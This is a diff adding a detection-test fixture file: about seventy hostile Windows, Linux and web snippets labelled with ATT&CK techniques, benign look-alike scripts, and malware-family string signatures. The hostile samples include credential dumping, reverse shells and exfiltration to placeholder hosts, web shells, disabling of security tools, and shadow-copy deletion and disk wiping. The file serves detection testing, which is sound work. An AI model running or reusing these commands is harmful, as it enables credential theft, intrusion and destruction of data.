@@ -1,0 +1,834 @@
+# Harmless text that imitates attack techniques (fake addresses, no payloads), and ordinary
+# scripts that look a little like them. Judged in memory, never run.
+# For `bad`, `mitre` is the technique whose rule must fire.
+
+[[bad]]
+name = "mimi"
+ext = "ps1"
+mitre = "T1003"
+text = '''.\tool.exe "privilege::debug" "sekurlsa::logonpasswords" exit'''
+
+[[bad]]
+name = "comsvcs"
+ext = "bat"
+mitre = "T1003.001"
+text = '''rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump 612 C:\Users\Public\a.bin full'''
+
+[[bad]]
+name = "procdump"
+ext = "bat"
+mitre = "T1003.001"
+text = '''procdump64.exe -accepteula -ma lsass.exe out.dmp'''
+
+[[bad]]
+name = "hives"
+ext = "bat"
+mitre = "T1003.002"
+text = '''reg save HKLM\SAM C:\Users\Public\sam.save
+reg save HKLM\SYSTEM C:\Users\Public\system.save'''
+
+[[bad]]
+name = "ntds"
+ext = "bat"
+mitre = "T1003.003"
+text = '''ntdsutil "ac i ntds" "ifm" "create full c:\temp\x" q q'''
+
+[[bad]]
+name = "roast"
+ext = "ps1"
+mitre = "T1558"
+text = '''.\Rubeus.exe kerberoast /outfile:hashes.txt'''
+
+[[bad]]
+name = "browsercopy"
+ext = "ps1"
+mitre = "T1555.003"
+text = '''$p = "$env:LOCALAPPDATA\Google\Chrome\User Data\Default\Login Data"
+Copy-Item $p "$env:TEMP\x.db"'''
+
+[[bad]]
+name = "discordtoken"
+ext = "py"
+mitre = "T1539"
+text = '''path = appdata + r"\discord\Local Storage\leveldb"
+tokens = find_token(path)
+requests.post("https://example.com/webhook", json={"t": tokens})'''
+
+[[bad]]
+name = "wallet"
+ext = "ps1"
+mitre = "T1005"
+text = '''Compress-Archive "$env:APPDATA\Exodus\exodus.wallet" "$env:TEMP\w.zip"'''
+
+[[bad]]
+name = "fakeprompt"
+ext = "ps1"
+mitre = "T1056.002"
+text = '''$c = $host.ui.PromptForCredential("Windows Security","Sign in again","","")
+$p = $c.GetNetworkCredential().Password
+Invoke-RestMethod -Uri https://discord.com/api/webhooks/123456789/abc -Method Post -Body $p'''
+
+[[bad]]
+name = "keylog"
+ext = "ps1"
+mitre = "T1056.001"
+text = '''$api = Add-Type -MemberDefinition '[DllImport("user32.dll")] public static extern short GetAsyncKeyState(int k);' -Name K -PassThru
+while($true){ if($api::GetAsyncKeyState(65)){ Add-Content "$env:TEMP\k.log" "a" } }'''
+
+[[bad]]
+name = "pykeylog"
+ext = "py"
+mitre = "T1056.001"
+text = '''from pynput import keyboard
+def on_press(key): requests.post("https://example.com/k", data=str(key))
+keyboard.Listener(on_press=on_press).start()'''
+
+[[bad]]
+name = "webcam"
+ext = "py"
+mitre = "T1125"
+text = '''import cv2, requests
+frame = cv2.VideoCapture(0).read()[1]
+requests.post("https://example.com/u", files={"f": frame})'''
+
+[[bad]]
+name = "mic"
+ext = "py"
+mitre = "T1123"
+text = '''import pyaudio
+data = pyaudio.PyAudio().open(rate=44100, input=True).read(44100)
+sock.sendall(data)'''
+
+[[bad]]
+name = "screen"
+ext = "py"
+mitre = "T1113"
+text = '''from PIL import ImageGrab
+ImageGrab.grab().save("s.png")
+requests.post("https://discord.com/api/webhooks/123456789/abc", files={"f": open("s.png","rb")})'''
+
+[[bad]]
+name = "clipsend"
+ext = "ps1"
+mitre = "T1115"
+text = '''$c = Get-Clipboard
+Invoke-RestMethod "https://api.telegram.org/bot123456789:AAA/sendMessage?chat_id=1&text=$c"'''
+
+[[bad]]
+name = "defpolicy"
+ext = "bat"
+mitre = "T1562.001"
+text = '''reg add "HKLM\SOFTWARE\Policies\Microsoft\Windows Defender" /v DisableAntiSpyware /t REG_DWORD /d 1 /f'''
+
+[[bad]]
+name = "secservice"
+ext = "bat"
+mitre = "T1562.001"
+text = '''sc stop WinDefend'''
+
+[[bad]]
+name = "evtlog"
+ext = "ps1"
+mitre = "T1070.001"
+text = '''Get-EventLog -List | ForEach-Object { Clear-EventLog -LogName $_.Log }'''
+
+[[bad]]
+name = "etw"
+ext = "ps1"
+mitre = "T1562.006"
+text = '''$a = Get-Proc ntdll.dll EtwEventWrite
+$vp.Invoke($a, 1, 0x40, [ref]$o)  # VirtualProtect
+[System.Runtime.InteropServices.Marshal]::Copy($patch, 0, $a, 1)'''
+
+[[bad]]
+name = "amsi"
+ext = "ps1"
+mitre = "T1562.001"
+text = '''$f = "AmsiScanBuffer"
+$addr = [W]::GetProcAddress($lib, $f)
+[W]::VirtualProtect($addr, 5, 0x40, [ref]$p)'''
+
+[[bad]]
+name = "uacoff"
+ext = "bat"
+mitre = "T1548.002"
+text = '''reg add HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System /v EnableLUA /t REG_DWORD /d 0 /f'''
+
+[[bad]]
+name = "timestomp"
+ext = "ps1"
+mitre = "T1070.006"
+text = '''(Get-Item .\a.exe).CreationTime = (Get-Item C:\Windows\explorer.exe).CreationTime
+(Get-Item .\a.exe).LastWriteTime = "01/01/2015 10:00:00"'''
+
+[[bad]]
+name = "selfdelete"
+ext = "bat"
+mitre = "T1070.004"
+text = '''ping 127.0.0.1 -n 3 >nul & del /f /q "%~f0"'''
+
+[[bad]]
+name = "safeboot"
+ext = "bat"
+mitre = "T1562.009"
+text = '''bcdedit /set {default} safeboot minimal'''
+
+[[bad]]
+name = "unmark"
+ext = "ps1"
+mitre = "T1553.005"
+text = '''Invoke-WebRequest https://example.com/t.exe -OutFile t.exe
+Unblock-File .\t.exe
+Start-Process .\t.exe'''
+
+[[bad]]
+name = "runtemp"
+ext = "bat"
+mitre = "T1547.001"
+text = '''reg add HKCU\Software\Microsoft\Windows\CurrentVersion\Run /v up /d "%TEMP%\up.exe" /f'''
+
+[[bad]]
+name = "service"
+ext = "bat"
+mitre = "T1543.003"
+text = '''sc create updsvc binpath= "C:\Users\Public\svc.exe" start= auto'''
+
+[[bad]]
+name = "task"
+ext = "bat"
+mitre = "T1053.005"
+text = '''schtasks /create /sc minute /mo 5 /tn upd /tr "powershell -w hidden -c calc"'''
+
+[[bad]]
+name = "ifeo"
+ext = "reg"
+mitre = "T1546.012"
+text = '''Windows Registry Editor Version 5.00
+[HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\notepad.exe]
+"Debugger"="C:\\Users\\Public\\x.exe"'''
+
+[[bad]]
+name = "psprofile"
+ext = "ps1"
+mitre = "T1546.013"
+text = '''Add-Content -Path $PROFILE -Value 'IEX (Invoke-WebRequest https://example.com/p.ps1)'
+'''
+
+[[bad]]
+name = "comhijack"
+ext = "ps1"
+mitre = "T1546.015"
+text = '''New-Item "HKCU:\Software\Classes\CLSID\{00000000-0000-0000-0000-000000000001}\InprocServer32" -Force
+Set-ItemProperty "HKCU:\Software\Classes\CLSID\{00000000-0000-0000-0000-000000000001}\InprocServer32" "(Default)" "C:\Users\Public\a.dll"'''
+
+[[bad]]
+name = "backdooruser"
+ext = "bat"
+mitre = "T1136.001"
+text = '''net user support P@ssw0rd123 /add
+net localgroup administrators support /add'''
+
+[[bad]]
+name = "rdp"
+ext = "bat"
+mitre = "T1021.001"
+text = '''reg add "HKLM\SYSTEM\CurrentControlSet\Control\Terminal Server" /v fDenyTSConnections /t REG_DWORD /d 0 /f
+netsh advfirewall firewall set rule group="remote desktop" new enable=Yes'''
+
+[[bad]]
+name = "recon"
+ext = "bat"
+mitre = "T1082"
+text = '''whoami > r.txt
+net user >> r.txt
+systeminfo >> r.txt
+curl -F file=@r.txt https://example.com/up
+curl -d @r.txt https://example.com/up'''
+
+[[bad]]
+name = "psexec"
+ext = "bat"
+mitre = "T1021.002"
+text = '''psexec.exe \\10.0.0.5 -u admin -p x cmd /c whoami'''
+
+[[bad]]
+name = "adminshare"
+ext = "bat"
+mitre = "T1570"
+text = '''copy /y payload.exe \\fileserver\admin$\temp\p.exe'''
+
+[[bad]]
+name = "tcpshell"
+ext = "ps1"
+mitre = "T1059.001"
+text = '''$c = New-Object System.Net.Sockets.TCPClient('example.com',4444)
+$s = $c.GetStream()
+while(($i = $s.Read($b,0,$b.Length)) -ne 0){ $r = (iex $d 2>&1) }'''
+
+[[bad]]
+name = "shelltool"
+ext = "bat"
+mitre = "T1059"
+text = '''nc.exe 203.0.113.5 4444 -e cmd.exe'''
+
+[[bad]]
+name = "bashshell"
+ext = "sh"
+mitre = "T1059.004"
+text = '''#!/bin/bash
+bash -i >& /dev/tcp/203.0.113.5/4444 0>&1'''
+
+[[bad]]
+name = "tunnel"
+ext = "bat"
+mitre = "T1572"
+text = '''ngrok.exe tcp 3389'''
+
+[[bad]]
+name = "chatbot"
+ext = "py"
+mitre = "T1102.002"
+text = '''URL = "https://api.telegram.org/bot123456789:AAA"
+for u in requests.get(URL + "/getUpdates").json()["result"]:
+    out = subprocess.check_output(u["message"]["text"], shell=True)'''
+
+[[bad]]
+name = "webhook"
+ext = "ps1"
+mitre = "T1567"
+text = '''$info = "$env:USERNAME on $env:COMPUTERNAME"
+Invoke-RestMethod -Uri "https://discord.com/api/webhooks/1234567890/abcdef" -Method Post -Body @{content=$info}'''
+
+[[bad]]
+name = "exfilfiles"
+ext = "ps1"
+mitre = "T1560.001"
+text = '''Compress-Archive "$env:USERPROFILE\Documents\*" "$env:TEMP\d.zip"
+(New-Object Net.WebClient).UploadFile("https://example.com/u", "$env:TEMP\d.zip")'''
+
+[[bad]]
+name = "bareip"
+ext = "ps1"
+mitre = "T1105"
+text = '''iwr http://203.0.113.9/a.exe -OutFile a.exe; Start-Process a.exe'''
+
+[[bad]]
+name = "paste"
+ext = "ps1"
+mitre = "T1105"
+text = '''iex (New-Object Net.WebClient).DownloadString('https://pastebin.com/raw/abc123')'''
+
+[[bad]]
+name = "attachment"
+ext = "bat"
+mitre = "T1105"
+text = '''curl -o x.exe https://cdn.discordapp.com/attachments/1/2/setup.exe && x.exe'''
+
+[[bad]]
+name = "pydl"
+ext = "py"
+mitre = "T1105"
+text = '''urllib.request.urlretrieve("https://example.com/update.exe", "u.exe")
+os.startfile("u.exe")'''
+
+[[bad]]
+name = "cmstp"
+ext = "bat"
+mitre = "T1218.003"
+text = '''cmstp.exe /s /ns C:\Users\Public\a.inf'''
+
+[[bad]]
+name = "regasm"
+ext = "bat"
+mitre = "T1218.009"
+text = '''C:\Windows\Microsoft.NET\Framework64\v4.0.30319\regasm.exe /U %TEMP%\a.dll'''
+
+[[bad]]
+name = "msbuild"
+ext = "bat"
+mitre = "T1127.001"
+text = '''msbuild.exe %TEMP%\build.xml'''
+
+[[bad]]
+name = "odbc"
+ext = "bat"
+mitre = "T1218.008"
+text = '''odbcconf.exe /a {REGSVR C:\Users\Public\a.dll}'''
+
+[[bad]]
+name = "forfiles"
+ext = "bat"
+mitre = "T1202"
+text = '''forfiles /p c:\windows\system32 /m notepad.exe /c "powershell -c calc"'''
+
+[[bad]]
+name = "rundll"
+ext = "bat"
+mitre = "T1218.011"
+text = '''rundll32.exe %APPDATA%\cache.dat,Start'''
+
+[[bad]]
+name = "driver"
+ext = "bat"
+mitre = "T1068"
+text = '''sc create drv type= kernel binPath= %TEMP%\drv.sys'''
+
+[[bad]]
+name = "portproxy"
+ext = "bat"
+mitre = "T1090.001"
+text = '''netsh interface portproxy add v4tov4 listenport=8080 connectaddress=10.0.0.5'''
+
+[[bad]]
+name = "inject"
+ext = "ps1"
+mitre = "T1055"
+text = '''$m = [K]::VirtualAllocEx($h, 0, $n, 0x3000, 0x40)
+[K]::WriteProcessMemory($h, $m, $buf, $n, [ref]0)
+[K]::CreateRemoteThread($h, 0, 0, $m, 0, 0, 0)'''
+
+[[bad]]
+name = "pyshell"
+ext = "py"
+mitre = "T1055"
+text = '''p = ctypes.windll.kernel32.VirtualAlloc(0, len(buf), 0x3000, 0x40)
+ctypes.windll.kernel32.RtlMoveMemory(p, buf, len(buf))'''
+
+[[bad]]
+name = "hollow"
+ext = "ps1"
+mitre = "T1055.012"
+text = '''NtUnmapViewOfSection($p.hProcess, $base)
+SetThreadContext($p.hThread, $ctx); ResumeThread($p.hThread)'''
+
+[[bad]]
+name = "note"
+ext = "txt"
+mitre = "T1486"
+text = '''ATTENTION! All your important files have been encrypted.
+To decrypt them you must pay 0.5 Bitcoin. Install Tor Browser and open our .onion page.'''
+
+[[bad]]
+name = "stopbackup"
+ext = "bat"
+mitre = "T1489"
+text = '''net stop "VSS" /y
+net stop "SQLWriter" /y
+net stop "VeeamBackupSvc" /y'''
+
+[[bad]]
+name = "shadowwmi"
+ext = "ps1"
+mitre = "T1490"
+text = '''Get-WmiObject Win32_ShadowCopy | ForEach-Object { $_.Delete() }'''
+
+[[bad]]
+name = "userdata"
+ext = "bat"
+mitre = "T1485"
+text = '''del /f /s /q "%USERPROFILE%\Documents\*"'''
+
+[[bad]]
+name = "rawdisk"
+ext = "py"
+mitre = "T1561.002"
+text = '''with open(r"\\.\PhysicalDrive0", "wb") as d:
+    d.write(b"\0" * 512)'''
+
+[[bad]]
+name = "miner"
+ext = "bat"
+mitre = "T1496"
+text = '''miner.exe -o stratum+tcp://pool.example.com:3333 -u wallet -p x'''
+
+[[bad]]
+name = "phpshell"
+ext = "php"
+mitre = "T1505.003"
+text = '''<?php if(isset($_POST['c'])){ system($_POST['c']); } ?>'''
+
+[[bad]]
+name = "phppacked"
+ext = "php"
+mitre = "T1505.003"
+text = '''<?php eval(gzinflate(base64_decode('S0ksSdQ31DMAAA=='))); ?>'''
+
+[[bad]]
+name = "aspshell"
+ext = "asp"
+mitre = "T1505.003"
+text = '''<% eval request("cmd") %>'''
+
+[[bad]]
+name = "jspshell"
+ext = "jsp"
+mitre = "T1505.003"
+text = '''<% Runtime.getRuntime().exec(request.getParameter("c")); %>'''
+
+[[bad]]
+name = "pyexec"
+ext = "py"
+mitre = "T1027"
+text = '''import base64
+exec(base64.b64decode("cHJpbnQoMSk="))'''
+
+[[bad]]
+name = "activex"
+ext = "js"
+mitre = "T1059.007"
+text = '''var h = new ActiveXObject("MSXML2.XMLHTTP"); h.open("GET","https://example.com/a.exe",false); h.send();
+var s = new ActiveXObject("ADODB.Stream"); s.Open(); s.Write(h.responseBody); s.SaveToFile("a.exe");
+new ActiveXObject("WScript.Shell").Run("a.exe");'''
+
+[[bad]]
+name = "hta"
+ext = "hta"
+mitre = "T1218.005"
+text = '''<script language="VBScript">CreateObject("WScript.Shell").Run "powershell -c calc", 0</script>'''
+
+[[bad]]
+name = "clickfix"
+ext = "html"
+mitre = "T1204.004"
+text = '''<div>Verify you are human: press Win + R, then Ctrl + V and Enter.</div>
+<script>navigator.clipboard.writeText("powershell -w hidden -c iwr https://example.com/x | iex")</script>'''
+
+[[bad]]
+name = "macro"
+ext = "vba"
+mitre = "T1204.002"
+text = '''Sub AutoOpen()
+  Shell("cmd /c calc.exe")
+End Sub'''
+
+[[bad]]
+name = "autoit"
+ext = "au3"
+mitre = "T1059.010"
+text = '''InetGet("https://example.com/a.exe", "a.exe")
+Run("a.exe")'''
+
+[[bad]]
+name = "ahk"
+ext = "ahk"
+mitre = "T1059.010"
+text = '''UrlDownloadToFile, https://example.com/a.exe, a.exe
+Run, a.exe'''
+
+[[bad]]
+name = "anydesk"
+ext = "bat"
+mitre = "T1219"
+text = '''echo s3cret | C:\ProgramData\anydesk.exe --set-password'''
+
+# ------------------------------------------------------------------ ordinary
+
+[[good]]
+name = "backup-docs"
+ext = "ps1"
+text = '''# Nightly backup of my documents to the NAS
+Compress-Archive "$env:USERPROFILE\Documents\*" "D:\Backup\docs-$(Get-Date -f yyyyMMdd).zip"'''
+
+[[good]]
+name = "sysreport"
+ext = "bat"
+text = '''systeminfo > info.txt
+ipconfig /all >> info.txt
+notepad info.txt'''
+
+[[good]]
+name = "eventlog-read"
+ext = "ps1"
+text = '''Get-WinEvent -LogName System -MaxEvents 20 | Format-Table TimeCreated, Message'''
+
+[[good]]
+name = "service-restart"
+ext = "bat"
+text = '''net stop spooler
+del /q C:\Windows\System32\spool\PRINTERS\*
+net start spooler'''
+
+[[good]]
+name = "dev-run"
+ext = "bat"
+text = '''@echo off
+cd /d "%~dp0"
+call npm install
+call npm run build'''
+
+[[good]]
+name = "reg-tweak"
+ext = "reg"
+text = '''Windows Registry Editor Version 5.00
+[HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Explorer\Advanced]
+"HideFileExt"=dword:00000000'''
+
+[[good]]
+name = "download-installer"
+ext = "ps1"
+text = '''Invoke-WebRequest "https://nodejs.org/dist/v22.0.0/node-v22.0.0-x64.msi" -OutFile node.msi
+Start-Process msiexec -ArgumentList "/i node.msi" -Wait'''
+
+[[good]]
+name = "local-health"
+ext = "ps1"
+text = '''Invoke-WebRequest http://192.168.1.10/health | Out-Null
+Start-Process notepad'''
+
+[[good]]
+name = "discord-notify"
+ext = "py"
+text = '''# tell the team the build finished
+requests.post("https://discord.com/api/webhooks/1234567890/abcdef", json={"content": "build ok"})'''
+
+[[good]]
+name = "telegram-reminder"
+ext = "py"
+text = '''requests.post("https://api.telegram.org/bot123456789:AAA/sendMessage", data={"chat_id": 1, "text": "water the plants"})'''
+
+[[good]]
+name = "pynput-macro"
+ext = "py"
+text = '''from pynput import keyboard
+def on_press(key):
+    if key == keyboard.Key.f6: toggle()
+keyboard.Listener(on_press=on_press).start()'''
+
+[[good]]
+name = "opencv-preview"
+ext = "py"
+text = '''import cv2
+cap = cv2.VideoCapture(0)
+while True:
+    cv2.imshow("preview", cap.read()[1])'''
+
+[[good]]
+name = "clipboard-tool"
+ext = "ps1"
+text = '''Get-Clipboard | Sort-Object | Set-Clipboard'''
+
+[[good]]
+name = "credential-use"
+ext = "ps1"
+text = '''$c = Get-Credential
+Invoke-Command -ComputerName server01 -Credential $c -ScriptBlock { Get-Service }'''
+
+[[good]]
+name = "chrome-profile-reset"
+ext = "bat"
+text = '''taskkill /im chrome.exe
+rd /s /q "%LOCALAPPDATA%\Google\Chrome\User Data\Default\Cache"'''
+
+[[good]]
+name = "defender-status"
+ext = "ps1"
+text = '''Get-MpComputerStatus | Select-Object RealTimeProtectionEnabled, AntivirusSignatureLastUpdated'''
+
+[[good]]
+name = "schtask-backup"
+ext = "bat"
+text = '''schtasks /create /sc daily /tn "Backup" /tr "C:\Tools\backup.cmd" /st 02:00'''
+
+[[good]]
+name = "run-key-app"
+ext = "ps1"
+text = '''Set-ItemProperty HKCU:\Software\Microsoft\Windows\CurrentVersion\Run -Name MyApp -Value "C:\Program Files\MyApp\app.exe"'''
+
+[[good]]
+name = "service-install"
+ext = "ps1"
+text = '''New-Service -Name MyAgent -BinaryPathName "C:\Program Files\MyAgent\agent.exe" -StartupType Automatic'''
+
+[[good]]
+name = "admin-add"
+ext = "ps1"
+text = '''Add-LocalGroupMember -Group "Administrators" -Member "CONTOSO\it-support"'''
+
+[[good]]
+name = "rdp-check"
+ext = "ps1"
+text = '''Get-ItemProperty "HKLM:\SYSTEM\CurrentControlSet\Control\Terminal Server" fDenyTSConnections'''
+
+[[good]]
+name = "network-copy"
+ext = "bat"
+text = '''robocopy C:\Work \\nas\backup\work /mir'''
+
+[[good]]
+name = "netsh-show"
+ext = "bat"
+text = '''netsh interface portproxy show all
+netsh advfirewall show allprofiles'''
+
+[[good]]
+name = "vss-list"
+ext = "bat"
+text = '''vssadmin list shadows'''
+
+[[good]]
+name = "uac-query"
+ext = "bat"
+text = '''reg query HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System /v EnableLUA'''
+
+[[good]]
+name = "dotnet-build"
+ext = "bat"
+text = '''msbuild.exe MyApp.sln /p:Configuration=Release
+regasm.exe "C:\Program Files\MyApp\MyApp.dll" /codebase'''
+
+[[good]]
+name = "ctypes-info"
+ext = "py"
+text = '''import ctypes
+size = ctypes.windll.user32.GetSystemMetrics(0)'''
+
+[[good]]
+name = "php-page"
+ext = "php"
+text = '''<?php
+$name = htmlspecialchars($_GET['name'] ?? 'there');
+echo "Hello, $name";'''
+
+[[good]]
+name = "asp-page"
+ext = "asp"
+text = '''<% Response.Write(Server.HTMLEncode(Request("q"))) %>'''
+
+[[good]]
+name = "jsp-page"
+ext = "jsp"
+text = '''<% String q = request.getParameter("q"); out.print(q); %>'''
+
+[[good]]
+name = "copy-button"
+ext = "html"
+text = '''<button onclick="navigator.clipboard.writeText(document.getElementById('c').innerText)">Copy</button>
+<pre id="c">npm install</pre>'''
+
+[[good]]
+name = "docs-powershell"
+ext = "html"
+text = '''<p>Open PowerShell and run:</p><pre>powershell -c Get-Help</pre>'''
+
+[[good]]
+name = "macro-format"
+ext = "vba"
+text = '''Sub AutoOpen()
+  ActiveDocument.Range.Font.Name = "Calibri"
+End Sub'''
+
+[[good]]
+name = "ahk-hotkey"
+ext = "ahk"
+text = '''^!n::
+Run, notepad.exe
+return'''
+
+[[good]]
+name = "decrypt-tool-docs"
+ext = "txt"
+text = '''How to decrypt a file with GPG: gpg --decrypt report.gpg > report.txt'''
+
+[[good]]
+name = "bitcoin-article"
+ext = "txt"
+text = '''Bitcoin is a cryptocurrency. Your files are not affected by its price.'''
+
+[[good]]
+name = "install-linux"
+ext = "sh"
+text = '''#!/bin/sh
+curl -fsSL https://get.docker.com -o get-docker.sh
+sh get-docker.sh'''
+
+[[good]]
+name = "base64-config"
+ext = "py"
+text = '''import base64, json
+settings = json.loads(base64.b64decode(open("settings.b64").read()))'''
+
+[[good]]
+name = "format-usb-help"
+ext = "bat"
+text = '''echo To format a USB stick use Disk Management.
+diskmgmt.msc'''
+
+[[good]]
+name = "cleanup-temp"
+ext = "bat"
+text = '''del /f /s /q "%TEMP%\*"
+rd /s /q "%USERPROFILE%\AppData\Local\Temp\build"'''
+
+# ------------------------------------------------------------------ programs
+# Not runnable: an MZ header followed by the strings. `rule` must match, or none.
+
+[[program]]
+name = "hacktool_mimikatz_binary"
+rule = "HackTool_Mimikatz_Binary"
+strings = ['sekurlsa::logonpasswords', 'gentilkiwi']
+
+[[program]]
+name = "hacktool_rubeus"
+rule = "HackTool_Rubeus"
+strings = ['Rubeus', 'kerberoast', 'asreproast']
+
+[[program]]
+name = "trojan_cobaltstrike_beacon"
+rule = "Trojan_CobaltStrike_Beacon"
+strings = ['beacon.x64.dll', 'ReflectiveLoader']
+
+[[program]]
+name = "trojan_metasploit_meterpreter"
+rule = "Trojan_Metasploit_Meterpreter"
+strings = ['stdapi_sys_process', 'core_channel_open']
+
+[[program]]
+name = "rat_asyncrat"
+rule = "RAT_AsyncRAT"
+strings = ['AsyncRAT', 'Anti_Analysis']
+
+[[program]]
+name = "rat_quasar"
+rule = "RAT_Quasar"
+strings = ['Quasar.Client', 'Quasar.Common']
+
+[[program]]
+name = "stealer_redline"
+rule = "Stealer_RedLine"
+strings = ['ScanPasswords', 'ScanCookies', 'ScanWallets']
+
+[[program]]
+name = "trojan_sliver_implant"
+rule = "Trojan_Sliver_Implant"
+strings = ['bishopfox/sliver', 'sliverpb']
+
+[[program]]
+name = "miner_xmrig"
+rule = "Miner_XMRig"
+strings = ['stratum+tcp://', 'donate-level', 'XMRig']
+
+[[program]]
+name = "ransom_program_with_note"
+rule = "Ransom_Program_With_Note"
+strings = ['files have been encrypted', 'bitcoin', 'delete shadows']
+
+[[program]]
+name = "stealer_generic_browser"
+rule = "Stealer_Generic_Browser"
+strings = ['\Login Data', '\Local State', 'encrypted_key', 'api.telegram.org']
+
+[[program]]
+name = "mentions-mimikatz"
+strings = ['this tool detects mimikatz']
+
+[[program]]
+name = "browser-importer"
+strings = ['\Login Data', '\Local State', 'encrypted_key']
+
+[[program]]
+name = "chat-client"
+strings = ['discord', 'api.telegram.org', 'wallet']
+
+[[program]]
+name = "backup-tool"
+strings = ['bitcoin', 'files are encrypted']
